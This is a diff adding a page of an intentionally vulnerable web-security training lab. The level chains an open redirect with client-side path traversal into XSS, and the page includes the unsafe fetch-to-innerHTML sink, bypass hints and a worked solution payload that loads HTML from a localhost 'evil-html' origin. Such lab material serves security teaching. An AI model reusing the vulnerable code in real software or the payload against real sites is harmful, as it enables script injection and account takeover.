@@ -1,0 +1,90 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="robots" content="noindex">
+  <title>Level 10 · Open redirect + CSPT · ChainLab</title>
+  <link rel="stylesheet" href="/assets/styles.css">
+  <script type="module" src="/assets/level10.js"></script>
+</head>
+<body>
+  <header class="topbar">
+    <a class="brand" href="/">ChainLab</a>
+    <nav aria-label="Levels">
+      <a href="/level1">1 · Traverse</a>
+      <a href="/level2">2 · Chain to XSS</a>
+      <a href="/level3">3 · Bypass</a>
+      <a href="/level4">4 · To ATO</a>
+      <a href="/level5">5 · Defended</a>
+      <a href="/cookies">6 · Cookies</a>
+      <a href="/cookies/defended">7 · Cookie fix</a>
+      <a href="/proxy">8 · Proxy</a>
+      <a href="/coop">9 · COOP</a>
+      <a href="/level10" aria-current="page">10 · Redirect</a>
+      <a href="/hard">Hard track</a>
+      <a href="/fixes">Fixes</a>
+    </nav>
+  </header>
+  <main>
+    <p class="kicker">Level 10 · Open redirect + CSPT</p>
+    <h1>Share preview</h1>
+    <p class="lead">The viewer fetches <code>/api/docs/&lt;name&gt;</code> and renders the response as HTML. The app ships share-link helpers that redirect. Find the open redirect, then use the viewer's CSPT to make the fetch follow it to content you control.</p>
+
+    <section class="card">
+      <div class="row">
+        <label>Document name
+          <input id="doc" autocomplete="off" spellcheck="false" placeholder="invoice-1001">
+        </label>
+        <button id="load">Load document</button>
+      </div>
+      <p id="status" class="status"></p>
+      <div id="preview" class="note-preview"></div>
+      <p id="xss-banner" class="banner" hidden></p>
+    </section>
+
+    <section class="card">
+      <h2>Redirect helpers (client source)</h2>
+      <pre class="code">const SHARE = {
+  redirect: (url) => `/api/redirect?url=${encodeURIComponent(url)}`,
+  returnTo: (to) => `/api/return?to=${encodeURIComponent(to)}`,
+};
+
+// viewer sink
+const response = await fetch(`/api/docs/${name}`);
+preview.innerHTML = await response.text();</pre>
+      <p class="muted">Test the helpers with an external destination and watch the address bar:</p>
+      <ul>
+        <li><a href="/api/redirect?url=http%3A%2F%2Flocalhost%3A57464%2Fevil-html" target="_blank" rel="noopener">/api/redirect?url=…</a></li>
+        <li><a href="/api/return?to=%2F%2Flocalhost%3A57464%2Fevil-html" target="_blank" rel="noopener">/api/return?to=…</a></li>
+        <li><a href="/api/link?to=%2Fapp%2Fdashboard" target="_blank" rel="noopener">/api/link?to=…</a></li>
+      </ul>
+      <p class="muted">The sibling origin hosts a proof page at <code>/evil-html</code>.</p>
+    </section>
+
+    <section class="card">
+      <h2>Request log</h2>
+      <p class="muted">The attempted URL, the resolved path, and — when a redirect was followed — the final URL.</p>
+      <ol id="log" class="log"></ol>
+    </section>
+
+    <details class="card">
+      <summary>Hints</summary>
+      <ol>
+        <li>Redirect parameters usually appear as <code>url</code>, <code>next</code>, <code>to</code>, <code>returnTo</code>, <code>continue</code>, or <code>redirect</code>.</li>
+        <li>One helper takes any absolute URL. Another checks only the first character — <code>startsWith('/')</code> still allows <code>//host</code>.</li>
+        <li><code>fetch</code> follows redirects by default. Traverse to the open redirect and pass your destination in the <code>url</code> query.</li>
+        <li>The sibling origin serves a proof page at <code>/evil-html</code> with permissive CORS.</li>
+      </ol>
+    </details>
+
+    <details class="card">
+      <summary>Solution</summary>
+      <p>Input: <code>..%2fredirect?url=http%3A%2F%2Flocalhost%3A57464%2Fevil-html</code></p>
+      <p>The encoded slashes pass the client path check. The server decodes them to <code>/api/redirect</code>, which sends a <code>302</code> to the sibling origin. The fetch follows it, reads the CORS-allowed HTML, and the viewer inserts it with <code>innerHTML</code>; the error handler runs in the app origin and reports the flag.</p>
+      <p>The <code>/api/return?to=//localhost:57464/evil-html</code> variant works too: the first-character check accepts the protocol-relative URL.</p>
+    </details>
+  </main>
+  <footer class="lab-footer">ChainLab is an intentionally vulnerable training app. Keep it on localhost; never expose it to a network you do not control.</footer>
+</body>
+</html>
